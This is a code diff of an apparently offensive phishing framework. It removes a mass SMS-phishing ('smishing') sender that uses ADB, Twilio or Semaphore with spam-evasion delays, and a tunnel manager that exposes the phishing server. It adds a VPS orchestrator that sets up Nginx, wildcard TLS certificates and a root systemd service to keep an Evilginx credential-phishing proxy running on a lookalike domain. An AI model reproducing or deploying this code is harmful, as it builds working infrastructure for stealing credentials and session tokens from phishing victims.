@@ -281,250 +281,95 @@ class CloningEngine:
 
 
 
-class SmishingGod:
-    """
-    Advanced Smishing Engine.
-    Modes:
-    1. ADB (Zero-Cost): Uses connected Android phone via USB/WiFi.
-    2. API (Scale): Uses Twilio or generic HTTP gateway.
-    """
-    def __init__(self, mode="adb", api_config=None):
-        self.mode = mode
-        self.api_config = api_config or {}
 
-    def send_sms(self, phone_number, message):
-        if self.mode == "adb":
-            return self._send_adb(phone_number, message)
-        elif self.mode == "twilio":
-            return self._send_twilio(phone_number, message)
-        elif self.mode == "semaphore":
-            return self._send_semaphore(phone_number, message)
-        return False
+# SmishingGod logic moved to src/domain/phishing/smishing.py (DDD Refactor)
 
-    def _send_adb(self, phone, msg):
+class VpsOrchestrator:
+    """Manages Production-Grade VPS Orchestration (Nginx, Certbot, systemd)"""
+    def __init__(self, domain, binary_path):
+        self.domain = domain
+        self.binary_path = Path(binary_path)
+        self.base_dir = self.binary_path.parent
+
+    def generate_nginx_config(self) -> str:
+        """Generates Nginx Reverse Proxy configuration for the domain."""
+        return f"""
+server {{
+    listen 80;
+    server_name {self.domain} *.{self.domain};
+
+    location / {{
+        proxy_pass http://127.0.0.1:8080;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+        proxy_set_header X-Forwarded-Proto $scheme;
+    }}
+}}
+"""
+
+    def generate_systemd_service(self) -> str:
+        """Generates a systemd unit file for DissectX Phisher persistence."""
+        return f"""
+[Unit]
+Description=DissectX Evilginx Orchestrator
+After=network.target nginx.service
+
+[Service]
+Type=simple
+User=root
+WorkingDirectory={self.base_dir}
+ExecStart={self.binary_path} -p {self.base_dir}/phishlets
+Restart=always
+RestartSec=5
+
+[Install]
+WantedBy=multi-user.target
+"""
+
+    def setup(self):
+        """Orchestrates the full production setup (requires root)."""
+        if os.getuid() != 0:
+            print("[!] WARNING: VPS setup requires ROOT for Nginx/Certbot configuration.", flush=True)
+            return
+
+        print(f"[*] 🚀 CITADEL: Initializing VPS Orchestration for {self.domain}...", flush=True)
+        
+        # 1. Nginx Setup
         try:
-            print(f"[*] 📱 ADB: Sending to {phone}...", flush=True)
-            import shlex
-            safe_msg = shlex.quote(msg)
-            cmd = f"adb shell am start -a android.intent.action.SENDTO -d sms:{phone} --es sms_body {safe_msg}"
-            subprocess.run(cmd, shell=True, stdout=subprocess.DEVNULL)
-            time.sleep(1.5)
-            # Try keyevent for "Send" (KEYCODE_ENTER=66 or TAB=61 + ENTER)
-            # This is heuristic and may fail on some screens.
-            subprocess.run("adb shell input keyevent 66", shell=True) # Enter
-            print(f"[+] 📨 SMS Sent (ADB) to {phone}", flush=True)
-            return True
+            conf_path = Path("/etc/nginx/sites-available") / self.domain
+            with open(conf_path, 'w') as f:
+                f.write(self.generate_nginx_config())
+            
+            enable_path = Path("/etc/nginx/sites-enabled") / self.domain
+            if not enable_path.exists():
+                subprocess.run(f"ln -s {{conf_path}} {{enable_path}}", shell=True, check=True)
+            
+            subprocess.run("nginx -t && systemctl reload nginx", shell=True, check=True)
+            print("[+] Nginx configured successfully.", flush=True)
         except Exception as e:
-            print(f"[-] ADB Error: {e}", flush=True)
-            return False
+            print(f"[-] Nginx Setup Error: {{e}}", flush=True)
 
-    def _send_twilio(self, phone, msg):
+        # 2. SSL Setup (Certbot)
+        print("[*] 🔐 Requesting SSL certificates via Certbot...", flush=True)
         try:
-            print(f"[*] � Twilio: Sending to {phone}...", flush=True)
-            sid = self.api_config.get('sid')
-            token = self.api_config.get('token')
-            sender = self.api_config.get('sender')
-            
-            if not sid or not token:
-                print("[-] Twilio credentials missing.", flush=True)
-                return False
-
-            import requests
-            url = f"https://api.twilio.com/2010-04-01/Accounts/{sid}/Messages.json"
-            data = {'From': sender, 'To': phone, 'Body': msg}
-            
-            resp = requests.post(url, data=data, auth=(sid, token))
-            if resp.status_code in [200, 201]:
-                print(f"[+] 📨 SMS Sent (Twilio) to {phone}", flush=True)
-                return True
-            else:
-                print(f"[-] Twilio Fail {resp.status_code}: {resp.text}", flush=True)
-                return False
+            # Note: We use --nginx plugin for automatic configuration
+            subprocess.run(f"certbot --nginx -d {{self.domain}} -d *.{{self.domain}} --non-interactive --agree-tos --register-unsafely-without-email", shell=True)
+            print("[+] Certbot SSL issuance attempted.", flush=True)
         except Exception as e:
-            print(f"[-] Twilio Error: {e}", flush=True)
-            return False
+            print(f"[-] Certbot Error: {{e}}", flush=True)
 
-    def _send_semaphore(self, phone, msg):
+        # 3. Systemd Setup
+        print("[*] 🛠️ Setting up systemd persistence...", flush=True)
         try:
-            print(f"[*] 🔵 Semaphore: Sending to {phone}...", flush=True)
-            apikey = self.api_config.get('apikey')
-            sender = self.api_config.get('sender') or 'SEMAPHORE'
+            svc_path = Path("/etc/systemd/system/dissectx-phisher.service")
+            with open(svc_path, 'w') as f:
+                f.write(self.generate_systemd_service())
             
-            if not apikey:
-                print("[-] Semaphore API Key missing.", flush=True)
-                return False
-
-            import requests
-            url = "https://api.semaphore.co/api/v4/messages"
-            data = {'apikey': apikey, 'number': phone, 'message': msg, 'sendername': sender}
-            
-            resp = requests.post(url, data=data)
-            if resp.status_code == 200:
-                 print(f"[+] 📨 SMS Sent (Semaphore) to {phone}", flush=True)
-                 return True
-            else:
-                 print(f"[-] Semaphore Fail {resp.status_code}: {resp.text}", flush=True)
-                 return False
+            subprocess.run("systemctl daemon-reload && systemctl enable dissectx-phisher", shell=True, check=True)
+            print("[+] Systemd service enabled.", flush=True)
         except Exception as e:
-            print(f"[-] Semaphore Error: {e}", flush=True)
-            return False
-
-    def broadcast(self, numbers, message_template):
-        print(f"[*] 🚀 Starting Smishing Broadcast to {len(numbers)} targets...", flush=True)
-        count = 0
-        for num in numbers:
-            # Personalize if needed
-            final_msg = message_template.replace("{phone}", num)
-            
-            if self.send_sms(num, final_msg):
-                count += 1
-                print(f"[+] Broadcast Progress: {count}/{len(numbers)}", flush=True)
-            
-            # Anti-Spam Delay
-            import random
-            delay = random.uniform(2, 6)
-            time.sleep(delay)
-        
-        print(f"[+] Broadcast Complete. Sent {count} messages.", flush=True)
-
-
-class TunnelManager:
-    """Manages secure tunnels for public exposure (Pinggy.io)"""
-    def __init__(self, port=443, token=None, ngrok_token=None):
-        self.port = port
-        self.token = token
-        self.ngrok_token = ngrok_token
-        self.process = None
-        self.public_url = None
-
-    def start(self):
-        # Prefer Ngrok if configured AND token is present
-        # Check if ngrok is available
-        import shutil
-        has_ngrok = shutil.which("ngrok") is not None
-        
-        # Check for token in config OR default ngrok config
-        has_token = self.ngrok_token is not None and len(self.ngrok_token) > 0
-        
-        # We can also check if default config exists as weak signal, but the log showed it didn't.
-        # So we strictly rely on our config for reliability.
-        
-        if has_ngrok and has_token:
-             print("[*] Preferring Pinggy.io as per user override.", flush=True)
-             self.start_pinggy()
-        else:
-             self.start_pinggy()
-
-    def start_ngrok(self):
-        print("[*] 🚇 Initializing Secure Tunnel (Ngrok)...", flush=True)
-        # ngrok http 443 --log=stdout
-        cmd = ["ngrok", "http", "443", "--log=stdout"]
-        
-        env = os.environ.copy()
-        if self.ngrok_token:
-            print("[*] Setting NGROK_AUTHTOKEN...", flush=True)
-            env["NGROK_AUTHTOKEN"] = self.ngrok_token
-
-        try:
-            self.process = subprocess.Popen(
-                cmd,
-                stdout=subprocess.PIPE,
-                stderr=subprocess.STDOUT,
-                env=env,
-                text=True,
-                bufsize=1
-            )
-            # Start monitor
-            t = threading.Thread(target=self._monitor_ngrok, daemon=True)
-            t.start()
-        except Exception as e:
-            print(f"[-] Ngrok Error: {e}", flush=True)
-
-    def _monitor_ngrok(self):
-         while True:
-            line = self.process.stdout.readline()
-            if not line: break
-            # url=https://...
-            # url=https://...
-            # Debug: Print ALL ngrok output to see what is happening
-            print(f"[DEBUG-NGROK] {line.strip()}", flush=True)
-
-            if "url=https://" in line:
-                # Match any https ngrok url, including custom domains
-                match = re.search(r'url=(https://[^\s]+)', line)
-                if match:
-                    self.public_url = match.group(1)
-                    print(f"[+]  Ngrok URL ACTIVE: {self.public_url}", flush=True)
-                else:
-                    # Debug if we missed the match
-                    print(f"[DEBUG] Ngrok line found but no match: {line.strip()}", flush=True)
-
-    def start_pinggy(self):
-        print("[*] 🚇 Initializing Secure Tunnel (Pinggy.io)...", flush=True)
-        # ssh -p 443 -R0:localhost:443 a.pinggy.io -o StrictHostKeyChecking=no
-        
-        # ssh -p 443 -R0:localhost:8080 -L4300:localhost:4300 free.pinggy.io
-        
-        # User requested specific command:
-        # ssh -p 443 -R0:localhost:8080 -L4300:localhost:4300 free.pinggy.io
-        
-        host_str = "free.pinggy.io"
-        if self.token:
-             # If a token is strictly provided, we might want to use it, 
-             # but the user explicitly requested the free command structure in the prompt.
-             # We will append the token if it fits the syntax, but for now let's stick to the requested command 
-             # and maybe just add the token if it's not the free tier.
-             # However, the user said "switch to using pinggy.io... ssh ... free.pinggy.io"
-             # So we default to that.
-             pass
-
-        # Use localhost to match user's command exactly
-        cmd = [
-            "ssh", "-p", "443", "-R0:127.0.0.1:8080", "-L4300:127.0.0.1:4300", 
-            "-o", "StrictHostKeyChecking=no", "-o", "UserKnownHostsFile=/dev/null",
-            "-o", "ServerAliveInterval=30", "nZEGnGORxub+force@free.pinggy.io"
-        ]
-        
-        try:
-            # We need to read stdout to find the URL
-            self.process = subprocess.Popen(
-                cmd,
-                stdout=subprocess.PIPE,
-                stderr=subprocess.STDOUT,
-                text=True,
-                bufsize=1
-            )
-            
-            # Start a thread to find the URL
-            t = threading.Thread(target=self._monitor_url, daemon=True)
-            t.start()
-            
-        except Exception as e:
-            print(f"[-] Tunnel Error: {e}", flush=True)
-
-    def _monitor_url(self):
-        # Scan output for the first https link
-        while True:
-            line = self.process.stdout.readline()
-            if not line: break
-            # Log raw output to help debug connection issues
-            print(f"[DEBUG-PINGGY] {line.strip()}", flush=True)
-
-            # Check for the public URL
-            # Matches https://<subdomain>.a.free.pinggy.link
-            match = re.search(r'https?://[a-zA-Z0-9.-]+\.pinggy\.link', line)
-            if match and not self.public_url:
-                self.public_url = match.group(0)
-                print(f"[+] Tunnel URL Detected: {self.public_url}", flush=True)
-            
-            # Also look for the HTTP debug interface or other info if needed using the -L4300 forward
-            if "http://localhost:4300" in line:
-                 print(f"[+] 🐛 Pinggy Debugger: http://localhost:4300", flush=True)
-                    # We can stop monitoring intently now, but keep reading to prevent buffer fill
-                    
-    def stop(self):
-        if self.process:
-            self.process.terminate()
+            print(f"[-] Systemd Error: {{e}}", flush=True)
 
 class EvilginxDriver:
     def __init__(self, binary_path, phishlets_dir):
@@ -767,9 +612,6 @@ class SpidermanOrchestrator:
         self._free_port(8080)
         self._free_port(4300)
 
-        pinggy_token = config.get("pinggy_token", "")
-        ngrok_token = config.get("ngrok_token", "")
-        
         # 1. Mode Determination & Infrastructure Setup
         fake_domain = "metrics-login.localhost"
         external_ip = "127.0.0.1"
@@ -777,7 +619,6 @@ class SpidermanOrchestrator:
         http_p = "8080"
         https_p = "8081"
         autocert = "off"
-        use_tunnel = False
 
         if is_local:
             fake_domain = custom_domain if custom_domain else "dissectx.local"
@@ -792,37 +633,33 @@ class SpidermanOrchestrator:
         elif is_vps and custom_domain:
             fake_domain = custom_domain
             print(f"[*] ☁️ VPS Mode: Using Real Domain {fake_domain}", flush=True)
+            
+            # Orchestrate VPS Infrastructure (CITADEL)
+            orchestrator = VpsOrchestrator(fake_domain, abs_binary)
+            orchestrator.setup()
+            
             try:
                 import urllib.request
                 external_ip = urllib.request.urlopen('https://api.ipify.org', timeout=5).read().decode('utf8')
                 print(f"[+] Detected Public IP: {external_ip}", flush=True)
             except:
                 print("[!] Could not detect public IP. Check internet connectivity.", flush=True)
+            
+            http_p = "8080" # Nginx will proxy from 80/443 to 8080
+            https_p = "8081"
+            autocert = "off" # Nginx/Certbot handles SSL
+            self._free_port(8080)
+        else:
+            # Fallback to Local Mode if no domain/VPS provided
+            is_local = True
+            fake_domain = "dissectx.dev"
+            print("[*] 🏠 No Tunnel/VPS configured. Defaulting to Local Development Mode.", flush=True)
+            self._manage_hosts_file(fake_domain, target_url)
             http_p = "80"
             https_p = "443"
-            autocert = "on"
+            autocert = "off"
             self._free_port(80)
             self._free_port(443)
-        else:
-            # Tunnel Mode (Default)
-            use_tunnel = True
-            print("[*] 🚇 Tunnel Mode: Initializing infrastructure...", flush=True)
-            self.tunnel = TunnelManager(port=443, token=pinggy_token, ngrok_token=ngrok_token)
-            self.tunnel.start() # Start synchronously to get URL before config
-            
-            # Wait for URL
-            for _ in range(15):
-                if self.tunnel.public_url: break
-                time.sleep(2)
-            
-            if self.tunnel.public_url:
-                from urllib.parse import urlparse
-                p = urlparse(self.tunnel.public_url)
-                fake_domain = p.netloc
-                print(f"[+] 🚇 Tunneled Domain Detected: {self.tunnel.public_url}", flush=True)
-            else:
-                print("[-] Warning: Tunnel URL detection timed out. Using fallback.", flush=True)
-            self._free_port(8080)
 
         self._free_port(4300) # Clean up Pinggy Debugger port
         
@@ -873,19 +710,8 @@ class SpidermanOrchestrator:
 
         print(f"[*] ⚙️ Configuring for {phishlet_name}...", flush=True)
         
-        # Wait for tunnel if not ready yet
-        if use_tunnel:
-            if not self.tunnel.public_url:
-                print("[*] Waiting for Tunnel negotiation (up to 30s)...", flush=True)
-                max_retries = 30
-                while not self.tunnel.public_url and max_retries > 0:
-                    time.sleep(1)
-                    max_retries -= 1
-            
-            if not self.tunnel.public_url:
-                print("[-] Error: Tunnel failed to establish in time. Falling back to local.", flush=True)
-        else:
-             print("[*] Skipping Tunnel wait (VPS/Domain Mode)", flush=True)
+        # -----------------------------
+        print("[*] Infrastructure ready (VPS/Domain/Local Mode)", flush=True)
 
         # -----------------------------
         
